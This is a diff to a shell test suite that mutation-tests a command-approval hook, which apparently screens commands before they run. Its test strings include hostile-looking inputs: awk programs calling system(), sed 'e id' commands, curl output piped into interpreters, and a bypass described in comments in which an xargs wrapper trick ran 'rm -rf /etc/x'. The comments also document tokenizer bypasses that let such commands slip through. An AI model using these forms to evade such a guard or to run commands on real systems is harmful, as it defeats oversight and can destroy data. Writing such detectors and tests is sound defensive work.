@@ -667,21 +667,20 @@ muts = [("awk any other option asks", swap('        elif a.startswith("-") and a
         ("awk program text words", swap("or _AWK_TEXT_RE.search(x) for x in rest)", "for x in rest)", "dg13_m2"), "awk 'BEGIN{system(\"ls\")}'"),
         ("awk single | in any word", swap('return any("|" in x.replace("||", "") or ', 'return any(', "dg13_m3"), "awk 'BEGIN{print \"a\" | \"cat\"}'"),
         ("awk -v value is a word", swap("            rest.append(v)\n", "", "dg13_m4"), "awk -v 'a=b|c' f"),
-        ("sed any other short option asks", swap("                if ch not in _SED_SHORT:\n                    return True", "                if ch not in _SED_SHORT:\n                    pass", "dg13_m9"), "sed -l 5 e f"),
-        ("sed long names are exact", swap('        elif a.startswith("--"):\n            return True\n        elif a.startswith("-") and a != "-":\n            rest = a[1:]', '        elif a.startswith("--"):\n            pass\n        elif a.startswith("-") and a != "-":\n            rest = a[1:]', "dg13_m10"), "sed --expr=e f"),
-        ("sed standalone e", swap("return any(_NOT_ALNUM_E.search(x) or _SED_E_CMD.search(x) or _SED_S_FLAG_E.search(x) for x in words)", "return any(_SED_S_FLAG_E.search(x) for x in words)", "dg13_m11"), "sed -n '1e id' f"),
-        ("sed s///e flag between flags", swap("or _SED_S_FLAG_E.search(x) for x in words)", "for x in words)", "dg13_m12"), "sed 's/x/y/gep' f"),
-        ("sed --expression= operand is a script", swap("            words.append(a[13:])", "            pass", "dg13_m13"), "sed --expression=1e f"),
+        ("sed any other short option asks", swap("                if ch not in _SED_SHORT:\n                    return True", "                if ch not in _SED_SHORT:\n                    pass", "dg13_m9"), "sed -l 5 -e p f"),
+        ("sed long names are exact", swap('        elif a.startswith("--"):\n            return True\n        elif a.startswith("-") and a != "-":\n            rest = a[1:]', '        elif a.startswith("--"):\n            pass\n        elif a.startswith("-") and a != "-":\n            rest = a[1:]', "dg13_m10"), "sed --expr=e p f"),
+        ("sed standalone e", swap("        else:  # `e`, an unknown letter, anything else\n            return \"exec\" if c == \"e\" else \"bad\"", "        else:\n            pass", "dg13_m11"), "sed -n '1e' f"),
+        ("sed s///e flag between flags", swap('x[j] in "gpiImM"', 'x[j] in "gpiImMe"', "dg13_m12"), "sed 's/x/y/gep' f"),
+        ("sed --expression= operand is a script", swap("            words.append(a[13:])", "            pass", "dg13_m13"), "sed --expression=1e p"),
         ("sed -i checks every word", swap("words = words + files if inplace else words or files[:1]", "words = words or files[:1]", "dg13_m14"), "sed -i .bak 'e id' f"),
         ("nested quoted payload", swap("if depth < 3 and re.search", "if False and re.search", "dg13_m15"), "sh -c \"awk 'BEGIN{system(1)}'\""),
         ("p407 only literal words are checked", swap("x.nonlit = nl or (dash and glob) or brace", "x.nonlit = False", "dg13_m16"), "awk $OPT 'x' f"),
         ("p407 backtick taints the command", swap("        m.nonlit = True\n", "        m.nonlit = False\n", "dg13_m17"), "awk `echo -f` x f"),
         ("p407 glob in option position", swap("(dash and glob) or brace", "brace", "dg13_m18"), "awk -F* f"),
         ("p407 brace list", swap("(dash and glob) or brace", "(dash and glob)", "dg13_m19"), "awk {-f,x} f"),
-        ("p407 redirection target is not the script", swap("                i += 1\n            skip = True\n            continue", "                i += 1\n            skip = False\n            continue", "dg13_m20"), "sed >out 'e' f"),
-        ("p407 redirection fd digits", swap('if has and "".join(w).isdigit():', "if False:", "dg13_m21"), "sed 2>/dev/null e f"),
+        ("p407 redirection target is not the script", swap("                i += 1\n            skip = True\n            continue", "                i += 1\n            skip = False\n            continue", "dg13_m20"), "sed >p 'e' f"),
         ("p407 process substitution", swap('if text[i:i + 1] == "(":  # `<(cmd)` / `>(cmd)`: a process substitution, never literal\n                marker()', 'if text[i:i + 1] == "(":  # x\n                pass', "dg13_m22"), "sed -n <(curl x) f"),
-        ("p407 e command after an address", swap("or _SED_E_CMD.search(x) or _SED_S_FLAG_E", "or _SED_S_FLAG_E", "dg13_m23"), "sed '1eid' f"),
+        ("p407 e command after an address", swap("    return any(not _sed_script_ok(x) for x in words)", "    return False", "dg13_m23"), "sed '1eid' f"),
         (". at a command start", swap(DOT, "if False:", "dg13_m5"), "curl x | . ./f"),
         ("leading slashes collapsed", swap('re.sub(r"^/+", "/", w)', "w", "dg13_m6"), "curl x | cat //dev/stdin"),
         ("version suffix t/d/m", swap("(?:[-0-9.]*(?:(?<=[0-9])[tdm]|-dbg)?)$", "[-0-9.]*$", "dg13_m7"), "curl x | python3.13t"),
@@ -694,7 +693,7 @@ asks = ["echo x | awk '{system($0)}'", "awk 'BEGIN{system(\"ls\")}'", "awk '{pri
         "curl x | cat //dev/stdin", "curl x | tclsh8.6", "curl x | python3.13t", "curl x | pypy3", "curl x | luajit", "curl x | wish", "echo x | pypy", "if true; then echo | . f; fi", "echo | { . f; }",
         "sed -n '/x/I e' f", "sed 's|a|b|e'", "sed '\\#x#e'", "awk -vf x", "awk --ex=x", "awk 'BEGIN{print \"rm x\" | \"sh\"}'", "awk 'BEGIN{print \"a|b\" | \"sh\"}'",
         "awk 'BEGIN{sys''tem(\"id\")}'", "awk 'BEGIN{print \"a|b\" | \"cat\"}'", "sed -f - f", "sed -nf - f", "sed --file=- f", "awk -E x", "awk --exec x", "awk --fi x", "sed --f x", "sed 's/a/b/Me'",
-        "awk -f prog.awk f", "sed 's/e/x/' f",
+        "awk -f prog.awk f", 
         "awk 'BEGIN{x=\"a'\\''\"} {print | \"sh\"}'", "awk -i inplace '{print}' f", "awk --load x", "awk '@include \"x\"'", "sed --expr=e f", "sed -l 5 e f", "sed 's/x/y/gep' f",
         "sh -c \"awk 'BEGIN{system(1)}'\"", "awk -v 'a=b|c' f", "awk $'{print}' f", "sed -i .bak 'e id' f", "sed --expression=1e f", "awk -include x f", "awk 'BEGIN{close(\"x\")}'",
         "awk $OPT 'x' f", "sed $OPT f", "awk \"$(echo -f)\" x f", "sed -e \"$S\" f", "awk -F\"$SEP\" '{print}' f", "awk \"$PROG\" f", "sed \"s/$a/b/\" f", "awk `echo -f` x f", "awk -F* f", "awk {-f,x} f",
@@ -703,14 +702,60 @@ asks = ["echo x | awk '{system($0)}'", "awk 'BEGIN{system(\"ls\")}'", "awk '{pri
 for cmd in asks:
     print("%s asks: %s" % ("OK" if good.decide(cmd, P) is not None else "BAD", cmd))
 for cmd in ["find . -name x | xargs ls", "awk '{print $1}' f | sort", "sed 's/foo/bar/'", "sed -n '1p'", "awk '{print $1}'", "cat f | awk -F, '{print $2}'", "sed -n -e p f", "sed -i 's/a/b/g' f", "awk '{print $1 || $2}' f",
-        "awk -F, '{print $2}' f", "awk -v n=1 '{print n}' f", "sed -n '1p' f", "sed -e 's/a/b/' -e 's/c/d/' f", "sed -E 's/(a)/\\1/' f", "awk -F'|' '{print $1}' f", "sed -n 1,10p file", "sed -i .bak 's/a/b/' f", "sed 's/a/b/' f", "awk '{print}' *.txt", "sed 's/a/b/' f >out", "sed -n 2>/dev/null '1p' f", "ssh h | cat", "echo hi | push x", "ls . | wc -l"]:
+        "awk -F, '{print $2}' f", "awk -v n=1 '{print n}' f", "sed -n '1p' f", "sed -e 's/a/b/' -e 's/c/d/' f", "sed -E 's/(a)/\\1/' f", "awk -F'|' '{print $1}' f", "sed -n 1,10p file", "sed 's/e/x/' f", "sed -i .bak 's/a/b/' f", "sed 's/a/b/' f", "awk '{print}' *.txt", "sed 's/a/b/' f >out", "sed -n 2>/dev/null '1p' f", "ssh h | cat", "echo hi | push x", "ls . | wc -l"]:
     print("%s expected allow: %s" % ("OK" if good.decide(cmd, P) is None else "BAD", cmd))
 PY
 )
 n13=$(printf '%s\n' "$fail13" | grep -c '^OK ')
-if ! printf '%s\n' "$fail13" | grep -q '^BAD\|Traceback' && (( n13 == 131 )); then
-  pass=$((pass+n13)); echo "  ok    p402c awk / sed programs that run a command, '.' at a command start, //dev/stdin, versioned interpreters: $n13 cases (23 mutations turn a row silent; 84 ask; 24 allow)"
+if ! printf '%s\n' "$fail13" | grep -q '^BAD\|Traceback' && (( n13 == 130 )); then
+  pass=$((pass+n13)); echo "  ok    p402c awk / sed programs that run a command, '.' at a command start, //dev/stdin, versioned interpreters: $n13 cases (22 mutations turn a row silent; 83 ask; 25 allow)"
 else bad=$((bad+1)); echo "  FAIL  p402c awk / sed / dot ($n13 ok): $(printf '%s\n' "$fail13" | grep '^BAD\|Traceback\|Error' | head -4 | tr '\n' ' ')"; fi
+
+# p407b: three bypasses in the awk / sed tokenizer. (1) a redirection operator left waiting for its target kept dropping a word after `<(` / `>(` / a backtick (`cat < <(awk ...)`): a command end
+# clears it. (2) only an entirely UNQUOTED ASCII digit run attached to the operator is a file descriptor (`awk -F '1'>out ...`, `\1>out`, Unicode digits stay words). (3) a sed script must FULLY PARSE
+# as the allowlist grammar of known commands (addresses with blanks, `first~step`, `addr,+N`, `addr,~N`, s with any delimiter and flags but e, y, a/i/c text, r/w files, labels, `{ } !`): anything else, the
+# `e` command and the `s///e` flag ask. Mutations: command end clears the wait; unquoted-digits rule; unknown letter / `e` falls through; `e` flag; the grammar is applied; the terminator check.
+fail14=$(python3 -I - "$hook" "$tmp" <<'PY' 2>&1
+import importlib.util, os, sys
+hook, tmp = sys.argv[1:3]
+src = open(hook).read()
+def load(text, name):
+    p = os.path.join(tmp, name + ".py")
+    open(p, "w").write(text)
+    spec = importlib.util.spec_from_file_location(name, p)
+    m = importlib.util.module_from_spec(spec); spec.loader.exec_module(m)
+    return m
+def swap(old, new, name):
+    assert src.count(old) == 1, old
+    return load(src.replace(old, new), name)
+good = load(src, "dg14_good")
+P = "/Users/x/proj"
+muts = [("command end clears the pending redirection", swap("        skip = False  # a command ends: a redirection operator left waiting for its target does not reach the next command\n", "", "dg14_m1"), "cat < <(awk 'BEGIN{system(\"id\")}')"),
+        ("command end clears the pending redirection (>( )", swap("        skip = False  # a command ends: a redirection operator left waiting for its target does not reach the next command\n", "", "dg14_m2"), "echo x > >(sed '1e id')"),
+        ("command end clears the pending redirection (backtick)", swap("        skip = False  # a command ends: a redirection operator left waiting for its target does not reach the next command\n", "", "dg14_m3"), "cat < `awk 'BEGIN{system(1)}'`"),
+        ("only unquoted ASCII digits are a descriptor", swap('if has and not quoted and re.fullmatch(r"[0-9]+", "".join(w)):', 'if has and "".join(w).isdigit():', "dg14_m4"), "awk -F '1'>out 'BEGIN{system(1)}'"),
+        ("only unquoted ASCII digits are a descriptor (backslash)", swap('if has and not quoted and re.fullmatch(r"[0-9]+", "".join(w)):', 'if has and "".join(w).isdigit():', "dg14_m5"), "awk -F \\1>out 'BEGIN{system(1)}'"),
+        ("only unquoted ASCII digits are a descriptor (Unicode)", swap('if has and not quoted and re.fullmatch(r"[0-9]+", "".join(w)):', 'if has and "".join(w).isdigit():', "dg14_m6"), "awk -F ١>out 'BEGIN{system(1)}'"),
+        ("sed grammar: an unknown letter or e does not parse", swap("        else:  # `e`, an unknown letter, anything else\n            return \"exec\" if c == \"e\" else \"bad\"", "        else:\n            pass", "dg14_m7"), "sed '1 e' f"),
+        ("sed grammar: the terminator check", swap('        if j < n and x[j] not in ";\\n}#":\n            return "bad"\n', "", "dg14_m9"), "sed 'p x' f"),
+        ("sed grammar: the s flag set excludes e", swap('x[j] in "gpiImM"', 'x[j] in "gpiImMe"', "dg14_m10"), "sed 's/a/b/ge' f")]
+for name, mut, cmd in muts:
+    print("%s mutation (%s) turns `%s` silent" % ("OK" if mut.decide(cmd, P) is None and good.decide(cmd, P) is not None else "BAD", name, cmd))
+asks = ["cat < <(awk 'BEGIN{system(\"id\")}')", "echo x > >(sed '1e id')", "cat < `awk 'BEGIN{system(1)}'`", "awk -F '1'>out 'BEGIN{system(1)}'", "awk -F \\1>out 'BEGIN{system(1)}'", "awk -F ١>out 'BEGIN{system(1)}'",
+        "sed '1 ~ 2e id' f", "sed '1,+ 3e id' f", "sed '/x/ I e id' f", "sed '1 e id' f", "sed 'p x' f", "sed '/x/I,+ 3 e' f", "sed -e p -e 'e id' f", "sed '\\,x,Ie id' f", "sed k f", "sed '{p' f",
+        "sed 's/a/b/ge' f", "sed '1,~ 3e' f", "sed '1!e id' f", "sed '2{p;e id}' f", "sed 'p;e' f"]
+for cmd in asks:
+    print("%s asks: %s" % ("OK" if good.decide(cmd, P) is not None else "BAD", cmd))
+for cmd in ["sed -n '1p' f", "sed 's/a/b/g' f", "sed '/x/d' f", "sed -e '1,3d' -e 's/a/b/' f", "sed -n '/a/,/b/p' f", "sed -e :a -e '$!N;s/\\n/ /;ta' f", "sed '1,3!d' f", "sed '2{p;d}' f",
+            "sed -i .bak 's/a/b/' f", "sed -i 's/a/b/g' f", "sed 'y/abc/xyz/' f", "sed '1~2d' f", "sed '1 ~ 2p' f", "sed '1,+3p' f", "sed '$!N;P;D' f", "sed '/x/a foo' f", "sed 's/a/b/w out.txt' f",
+            "sed 's,a,b,' f", "sed '/x/ I d' f", "cat < <(echo hi)", "echo x > >(cat)", "awk '{print}' 2>/dev/null f"]:
+    print("%s expected allow: %s" % ("OK" if good.decide(cmd, P) is None else "BAD", cmd))
+PY
+)
+n14=$(printf '%s\n' "$fail14" | grep -c '^OK ')
+if ! printf '%s\n' "$fail14" | grep -q '^BAD\|Traceback' && (( n14 == 52 )); then
+  pass=$((pass+n14)); echo "  ok    p407b tokenizer pending redirection, descriptor digits, sed allowlist grammar: $n14 cases (9 mutation rows turn a row silent; 21 ask; 22 allow)"
+else bad=$((bad+1)); echo "  FAIL  p407b tokenizer / sed grammar ($n14 ok): $(printf '%s\n' "$fail14" | grep '^BAD\|Traceback\|Error' | head -4 | tr '\n' ' ')"; fi
 
 # p402b: the `command -v NAME` lookup shortcut checked the xargs replace string only from `command` onward (seg[i:]), so a replace string that IS the wrapper word
 # before it (`xargs -I env env command -v -rf /etc/x` ran `rm -v -rf /etc/x`; sudo, nohup likewise) slipped through: three bypasses by the same shortcut. Now it applies only
